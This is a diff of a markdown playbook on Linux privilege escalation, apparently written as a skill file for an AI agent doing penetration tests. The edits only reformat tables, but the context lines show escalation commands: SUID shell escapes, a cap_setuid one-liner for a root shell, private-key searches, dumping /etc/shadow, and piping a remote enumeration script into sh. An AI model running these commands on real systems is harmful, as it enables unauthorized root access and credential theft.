@@ -8,7 +8,6 @@ description: >-
 
 **Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed..**
 
-
 ## 0. RELATED ROUTING
 
 Before going deep, consider loading:
@@ -104,7 +103,7 @@ find / -name "id_rsa" -o -name "*.pem" -o -name "*.key" 2>/dev/null
 ### Quick-Win SUID Escalations
 
 | Binary | Command |
-| ---|---|
+| --- | --- |
 | `bash` | `bash -p` |
 | `find` | `find . -exec /bin/sh -p \; -quit` |
 | `vim` | `vim -c ':!/bin/sh'` |
@@ -131,7 +130,7 @@ gcc -shared -fPIC -o /writable/path/libevil.so evil.c
 ## 3. CAPABILITIES ABUSE
 
 | Capability | Risk | Exploitation |
-| ---|---|---|
+| --- | --- | --- |
 | `cap_setuid` | **Critical** | `python3 -c 'import os;os.setuid(0);os.system("/bin/bash")'` |
 | `cap_dac_override` | **Critical** | Read/write any file regardless of permissions |
 | `cap_dac_read_search` | **High** | Read any file — dump `/etc/shadow` |
@@ -291,7 +290,7 @@ EOF
 ## 10. AUTOMATED TOOLS
 
 | Tool | Purpose | Command |
-|---|---|---|
+| --- | --- | --- |
 | **LinPEAS** | Comprehensive enumeration | `curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh \| sh` |
 | **linux-exploit-suggester** | Kernel exploit suggestions | `./linux-exploit-suggester.sh` |
 | **pspy** | Monitor processes (no root needed) | `./pspy64` |
